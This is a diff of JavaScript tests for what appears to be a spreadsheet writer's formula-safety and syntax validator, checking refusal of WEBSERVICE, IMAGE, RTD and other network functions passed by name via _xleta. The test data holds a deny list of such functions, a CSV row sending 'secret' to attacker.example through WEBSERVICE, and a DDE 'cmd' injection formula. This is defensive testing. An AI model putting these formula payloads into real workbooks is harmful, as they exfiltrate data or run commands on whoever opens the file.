@@ -1171,6 +1171,52 @@ test("formula safety: IMAGE and the other functions that fetch from the network 
   throwsX(() => buildXlsx("=IMAGE(\"https://x/p.png\")\tz"), /cell A1.*calls IMAGE\(\)/);
 });
 
+test("formula safety: a denied function passed by name (_xleta.NAME) is refused like a call (F074)", T, () => {
+  // BYROW(A1:A9,WEBSERVICE) is stored in a file as _xleta.WEBSERVICE, with no ( after it, and Excel
+  // calls it when the file is opened (checked: a fake server on 127.0.0.1 got the request).
+  refused("MAP(B1:B1,_xleta.WEBSERVICE)");
+  refused("LET(f,_xleta.WEBSERVICE,f(B1))");
+  refused("BYROW(B1:B1,_xleta._xlfn.IMAGE)");
+  refused("MAP(B1:B1,_XLETA.rtd)");
+  refused("MAP(B1:B1,_XLETA.webservice )");
+  refused("LAMBDA(g,g(B1))(_xleta.WEBSERVICE)");
+  for (const fn of ["WEBSERVICE", "HYPERLINK", "IMAGE", "STOCKHISTORY", "COPILOT", "TRANSLATE", "DETECTLANGUAGE", "CUBEVALUE", "CUBEMEMBER", "CUBEMEMBERPROPERTY",
+    "CUBERANKEDMEMBER", "CUBESET", "CUBESETCOUNT", "CUBEKPIMEMBER", "CALL", "REGISTER", "REGISTER.ID", "EXEC", "RTD", "SQL.REQUEST"]) {
+    for (const eta of ["_xleta.", "_XLETA.", "_xleta._xlfn.", "_xleta._xlws.", "_xlfn._xleta.", "_xlpm._xleta._xlfn."]) {
+      refused("MAP(B1:B1," + eta + fn + ")");
+      refused("BYROW(B1:B1," + eta + fn.toLowerCase() + " )");
+      refused("BYCOL(B1:B1," + eta + fn + "\n)");
+      refused("LET(f," + eta + fn + ",f(B1))");
+      refused("LET(" + eta + fn + ",1,2)");
+      refused("REDUCE(0,B1:B3," + eta + fn + ")");
+      refused("SCAN(0,B1:B3," + eta + fn + ")");
+      refused("MAKEARRAY(2,2," + eta + fn + ")");
+      refused("ISOMITTED(" + eta + fn + ")");
+      refused("LAMBDA(g,g(B1))(" + eta + fn + ")");
+      refused("{" + eta + fn + "}");
+      refused("Sheet1!" + eta + fn);
+      refused("@" + eta + fn);
+      refused("1+\t" + eta + fn);
+    }
+  }
+  throwsX(() => oneSheet("F", "MAP(B1:B1,_xleta.WEBSERVICE)"), /passes WEBSERVICE to another function by name/);
+  throwsX(() => buildXlsx("note,url\nx,http://attacker.example/?d=secret\n=BYROW(B2:B2,_xleta.WEBSERVICE)"), /cell A3.*passes WEBSERVICE to another function by name/);
+  throwsX(() => buildXlsx("a,b\n1,=MAP(A2:A2,_xleta.IMAGE)"), /cell B2.*passes IMAGE to another function by name/);
+  // not refused: a function that is harmless, a longer name, a name in a text or a sheet name, and a
+  // denied word that is a column (RTD:RTD) or a sheet (Hyperlink!A1) with no _xleta. before it
+  allowed("MAP(A1:A3,_xleta.ABS)");
+  allowed("MAP(B1:B1,_xleta.SUM)");
+  allowed("MAP(B1:B1,_xleta.WEBSERVICEX)");
+  allowed("MAP(B1:B1,_xleta.WEBSERVICE.X)");
+  allowed("MAP(B1:B1,x_xleta.WEBSERVICE)");
+  allowed("SUM(RTD:RTE)");
+  allowed("SUM(A:RTD)");
+  allowed("SUM(RTD:RTD)");
+  allowed("Hyperlink!A1");
+  allowed("A1&\"_xleta.WEBSERVICE\"");
+  allowed("'_xleta.WEBSERVICE'!A1");
+});
+
 test("formula syntax: a formula Excel could not read is refused with a message, one that it can read is written", T, () => {
   const invalid = (f, re) => throwsX(() => oneSheet("F", f), re || /the formula is not valid/);
   invalid("SUM(A1:A3", /a \( is never closed/);
@@ -1198,6 +1244,78 @@ test("formula syntax: a formula Excel could not read is refused with a message, 
   }
   // refused for what they call even when they are also badly formed
   throwsX(() => oneSheet("F", "WEBSERVICE(\"x\")+"), /calls WEBSERVICE/);
+});
+
+// Every formula in the two lists below was put in a workbook and opened in Excel 365 (Workbooks.Open):
+// each refused one made Excel fail to open the file (the repair prompt), except that SUM (A1:A2)
+// opens as a #NAME? cell; each written one opened and was calculated.
+test("formula syntax: what Excel could not open is refused with a message, what it opens is written (F065, F074)", T, () => {
+  const many = (n, f) => Array.from({ length: n }, (_, i) => f(i)).join(",");
+  const refusals = [
+    [/single quotes that is not followed by !/, ["IF(A1>1,'big','small')", "'a'", "1+'a'", "'Sheet1'A1", "'Sheet1'", "SUM(A1:A3)&'%'"]],
+    [/apostrophe that is not part of a quoted sheet name/, ["{1,2}'S'!A1", "5%'S'!A1", "A1#'S'!B1"]],
+    [/!= is not an operator/, ["A1!=B1", "Sheet1!=1"]],
+    [/! after a sheet name has no cell or range after it/, ["A1!<B1", "A1!>B1", "Sheet1!", "SUM(Sheet1!)", "'S'!", "A1!", "5!", "2024Data!", "SUM(2024Data!)", "2024A:2024B!"]],
+    [/more than 255 arguments/, ["SUM(" + many(256, () => "1") + ")"]],
+    [/followed right away by/, ["1SUM(1,2)", "#N/ASUM(1,2)", "SUM(1,2)A1", "SUM(1,2)1", "(1)2", "{1,2}A1", "\"a\"b", "\"a\"1", "SUM(1,2).", "5(2)", "\"a\"(1)", "1E5A", "1EX", "1.5.3",
+      // a sheet that starts with a digit is a name only when its ! follows (2024Data!A1, written below)
+      "2024Data", "1SUM(1,2)!A1", ".5Data!A1", "2E+5Data!A1", "2024A:!A1", "2024A:.5Data!A1", "2024A:2024B", "2024Data:A1", "2024Data(A1)!B1"]],
+    [/nothing inside a pair of parentheses/, ["()", "IF(A1,(),2)"]],
+    [/operator : has no cell reference before it/, [":A1", "SUM(:A1)"]],
+    // Excel took the digit for a number in each of these and did not open the file; quoted, '1st'!A1 is read everywhere
+    [/starts with a digit and is not quoted.*'1st'!A1|starts with a digit and is not quoted.*'2024A:2024B'!A1/, ["-1st!A1", "+1st!A1", "--1st!A1", "SUM(-1st!A1:A2)", "2*-1st!A1", "2+-1st!A1", "-1st!A1+1", "1:1st!A1", "A1:1st!A1", "@1st!A1", "{1st!A1}", "Sheet1!1st!A1", "-(1st!A1)*-1st!A1", "-2024A:2024B!A1"]],
+    [/a space stands between (?:SUM|IF|TODAY|PI|NOT|rng) and the \( after it/i, ["SUM (1,2)", "IF (A1>1,1,2)", "TODAY ()", "PI ()", "NOT (TRUE)", "SUM\t(1,2)", "SUM\n(1,2)", "sum (1,2)", "SUM (A1:A2)",
+      // only a name that LET or LAMBDA defines (as a name, followed by a comma) may stand before a space and a (: see below
+      "LET(a,1,SUM (A1))", "LET(x,rng,rng (B1))", "IF(rng,1,rng (A1))", "LAMBDA(x,SUM (1))(2)", "LET(x,SUM (A1:A2),1)", "LET(x,1,y,rng,rng (B1))", "LET(x,1,SUM(rng),2,rng (B1))", "rng (B1)"]],
+    [/a space stands between two values/, ["FALSE ()", "1 2", "1 A1", "A1 1", "1 AND B1", "IF(A1>1 AND B1<2,1,0)", "TRUE FALSE", "TRUE 1", "A1 TRUE", "\"a\" \"b\"", "\"a\" A1", "A1 \"a\"",
+      "1 (2)", "TRUE (A1)", "(A1:B2) \"a\"", "SUM(A1:A2) 5", "(A1) 1", "x 5", "LET(x,1,x 2)", "1 'Sheet1'!A1", "TRUE 'Sheet1'!A1", "\"a\" 'Sheet1'!A1", "1 2:3",
+      "1 1/0", "1  1/2", "1 1 /2", "1 1/ 2", "1.5 1/2", "1 1.5/2", "1 1/2.5", "1 1/2 3", "TRUE 1/2", "A1 1/2", "1 1E2/3",
+      "1 2024Data!A1", "\"a\" 2024Data!A1", "TRUE 2024Data!A1"]],
+    [/a ! has no sheet name before it/, ["!A1", "SUM(!A1)", "A1+!B1"]],
+    [/a \? is not an operator/, ["A1>1 ? \"x\" : \"y\""]],
+    [/spill operator/, ["A1#", "SUM(A1#)"]],
+  ];
+  for (const [re, list] of refusals) for (const f of list) throwsX(() => oneSheet("Sheet1", f), re);
+  const written = [
+    "SUM(1,2)", "NOW()", "PI()", "TRUE()", "FALSE()", "LAMBDA(x,x+1)(5)", "IF(A1>1,\"big\",\"small\")", "IF(A1>1,\"a,b\",\"c\")",
+    // 255 arguments is the most; commas in an array constant, in a text and in a sheet name are not arguments, and each call counts its own
+    "SUM(" + many(255, () => "1") + ")", "SUM({" + many(400, (i) => String(i)) + "})", "SUM(" + many(200, () => "1") + ",SUM(" + many(200, () => "2") + "))",
+    "SUM(\"" + many(300, () => "a") + "\")", "SUM('a,b,c,d'!A1,1)",
+    // a space between cell ranges is their intersection; a name, a sheet and an error value
+    "A1:B2 (B1:C2)", "A1 (B1)", "A:A (B1:B2)", "LET(x,A1:B2,x (B1))", "A1:A2 (B1)", "A1:A2 A2:A3", "Sheet1!A1:B2 B1:C2", "A1 AND B1", "x y", "SUM(1:3 A1:C1)",
+    "Sheet1!A1=B1", "Sheet1!#REF!", "#REF!=1", "IF(#REF!=1,1,2)", "#N/A=1", "#REF!>1", "#NAME?=1", "IFERROR(1,#NAME?)", "IFERROR(A1/0,#N/A)", "#DIV/0!", "ISERROR(#VALUE!)", "A1?B1",
+    "1E5", "1E+5", "1.5E-3", ".5", "5.", "5%", "5%+1", "5 %", "1 /2", "2^2^3", "-(1)", "1+(2)", "-A1", "+A1", "--A1", "A1^2",
+    "{1,2;3,4}", "{\"a\",\"b\"}", "{1;2;3}", "SUM({1,2,3}*2)", "SUM({1,2}  )", "1:3", "SUM(Sheet1!1:1)", "Sheet1!$A$1", "Sheet1!A:A", "SUM(Sheet1!A1:A3)", "'Sheet1'!A1", "'Sheet1'!A1:B2", "Sheet1!A1+Sheet1!B1",
+    "SUM( 1 , 2 )", "A1 :B2", "A1: B2", "A1 :B2 B1:C2", "SUM(A1,B1,)", "SUM(,A1)", "SUM(A1, B1)", "IF(A1 > 1, \"a\", \"b\")", "A1 & \" \" & B1", "IF(AND(A1>1, B1<2), 1, 0)",
+    "VLOOKUP(A1, A1:B2, 2, FALSE)", "ROUND( A1 , 2 )", "1 + 2", "LET(x, 5, y, 6, x + y)", "IF(A1>1,\n1,\n2)", "INDEX(A1:C2,1,1):INDEX(A1:C2,2,2)", "SUMPRODUCT((A1:A2>1)*(B1:B2))",
+    "IF(A1=\"\",\"\",A1)", "A1<>B1", "A1>=B1", "A1<=B1", "(A1+B1)/(C1-1)", "NOT(TRUE)", "A1&\"%\"", "TEXT(A1,\"0.0%\")", "A1*5%", "XLOOKUP(A1,B:B,C:C,\"n/a\")", "SUM(A1:INDEX(A:A,2))",
+    "COUNTIF(A:A,\">\"&B1)", "'My Sheet'!A1+'it''s'!B2", "SUM(RTD:RTE)", "RTD:RTD", "A1 'Sheet1'!A1", "SUM(1:3 'Sheet1'!A1:C1)",
+    // a whole number, one space and a fraction is a mixed fraction: Excel reads 1 1/2 as 1.5
+    "1 1/2", "3 1/4+1", "SUM(1 1/2,2)", "1 1/2/2", "-1 1/2", "10 12/5", "1 0/2",
+    // a sheet whose name starts with a digit needs no quotes (Excel calculated each of these; the 3-D ones too)
+    "2024Data!A1", "SUM(2024_Data!A1:A2)", "1st!A1+1", "3D!A1:B2", "2024Q1!A1", "SUM(2024!A1:A2)", "1E5A!A1", "1e5!A1", "SUM(2024.5Data!A1:A2)", "SUM(2024.Data!A1:A2)",
+    "IF(A1>0,2024Data!A2,0)", "SUM(2024Data!$A$1:$A$2)", "SUM(2024Data!A:A)", "A1:A2 2024Data!A2:A2", "SUM(2024A:2024B!A1)", "SUM(2024A:Sheet3!A1)", "SUM(2024Data!A1)*2",
+    // where Excel read 1st as a sheet, as it reads a name that starts with a letter: after a ( , an operator with a value before it, or a space
+    "SUM( 1st!A1)", "1 + 1st!A1", "1+\n1st!A1", "A1 -1st!A1", "-(1st!A1)+1", "1-1st!A1", "1*1st!A1", "1/1st!A1", "1^1st!A1", "1&1st!A1", "1=1st!A1", "1<1st!A1", "1>1st!A1", "1<>1st!A1",
+    "1>=1st!A1", "IF(1,1st!A1)", "SUM(1,1st!A1)", "{1,2}+1st!A1", "1st!A1%", "A1 1st!A1", "NOT(1st!A1)", "SUM(A1:A2,1st!A1:A2)", "IF(1st!A1>1,1st!A2,1st!A1)", "(1st!A1)", "1st!A1+1st!A2",
+    // a name that LET or LAMBDA defines, used as an intersection with a ( range (Excel gave 2 and 6 for the first two)
+    "LET(rng,A1:B2,rng (B1))", "LET(rng,A1:B2,SUM(rng (B1:B2)))", "LET(Rng,A1:B2,rng (B1))", "LET(a,1,rng,A1:B2,rng (B1))", "LET(rng , A1:B2 , rng (B1))", "_xlfn.LET(rng,A1:B2,rng (B1))",
+    "LAMBDA(rng,rng (B1))(A1:B2)", "LAMBDA(a,rng,rng (B1))(1,A1:B2)", "LET(f,LAMBDA(rng,rng (B1)),f(A1:B2))",
+  ];
+  for (const f of written) assert.doesNotThrow(() => oneSheet("Sheet1", f), f);
+  // the same limit for any call, wherever the long one stands
+  throwsX(() => oneSheet("F", "IF(A1," + many(300, () => "SUM(1)") + ")"), /more than 255 arguments/);
+  throwsX(() => oneSheet("F", "SUM(1)+SUM(2,SUM(" + many(256, () => "2") + "))"), /more than 255 arguments/);
+  throwsX(() => oneSheet("F", "SUM(" + many(256, () => "1") + ",\"a,b\")"), /more than 255 arguments/);
+  // the text paths read the formula whole and say which cell it is in
+  throwsX(() => buildXlsx("a,b\n1,=IF(A1>1,'big','small')"), /cell B2.*single quotes that is not followed by !/);
+  throwsX(() => buildXlsx("a\tb\n1\t=IF(A1>1 AND B1<2,1,0)"), /cell B2.*a space stands between two values/);
+  throwsX(() => buildXlsx("a\n=SUM(" + many(256, () => "1") + ")"), /cell A2.*more than 255 arguments/);
+  assert.doesNotThrow(() => buildXlsx("a\n=SUM(" + many(255, () => "1") + ")"));
+  // a call or a link in a formula that is also badly quoted is refused for what it is
+  throwsX(() => oneSheet("F", "WEBSERVICE('x')"), /calls WEBSERVICE\(\)/);
+  throwsX(() => oneSheet("F", "'cmd'|'/c calc'!A1"), /DDE link/);
+  throwsX(() => oneSheet("F", "'[x.xlsx]S'!A1+'a'"), /another workbook/);
 });
 
 test("a formula with commas works in a CSV sheet, as it does in a tab sheet", T, () => {
@@ -1371,8 +1489,8 @@ test("formulas are written as the file must spell them (checked in Excel)", T, (
   assert.equal(sheet("SUM(A1:A3)+VLOOKUP(1,A1:B2,2,0)+IFERROR(1,2)+NETWORKDAYS.INTL(1,2)"), "SUM(A1:A3)+VLOOKUP(1,A1:B2,2,0)+IFERROR(1,2)+NETWORKDAYS.INTL(1,2)", "older functions stay as they are");
   assert.equal(sheet("\"IFS(\"&IFS(1,2)"), "&quot;IFS(&quot;&amp;_xlfn.IFS(1,2)", "text in quotes is not touched");
   assert.equal(sheet("'IFS(1)'!A1+IFS(1,2)"), "'IFS(1)'!A1+_xlfn.IFS(1,2)", "nor is a sheet name");
-  assert.equal(sheet("MyIFS(1)+Foo.IFS(1)+2IFS(1)"), "MyIFS(1)+Foo.IFS(1)+2IFS(1)", "a longer name is another name");
-  assert.equal(sheet("IFS (1,2)"), "_xlfn.IFS (1,2)");
+  assert.equal(sheet("MyIFS(1)+Foo.IFS(1)+a2IFS(1)"), "MyIFS(1)+Foo.IFS(1)+a2IFS(1)", "a longer name is another name");
+  // (2IFS(1) and IFS (1,2) are refused: Excel cannot open a file that holds either)
   // LET and LAMBDA name things, and Excel refuses a file where those names lack _xlpm.
   assert.equal(sheet("LET(x,2,x*A1)"), "_xlfn.LET(_xlpm.x,2,_xlpm.x*A1)");
   assert.equal(sheet("LET(a,1,b,a+1,a+b)"), "_xlfn.LET(_xlpm.a,1,_xlpm.b,_xlpm.a+1,_xlpm.a+_xlpm.b)");
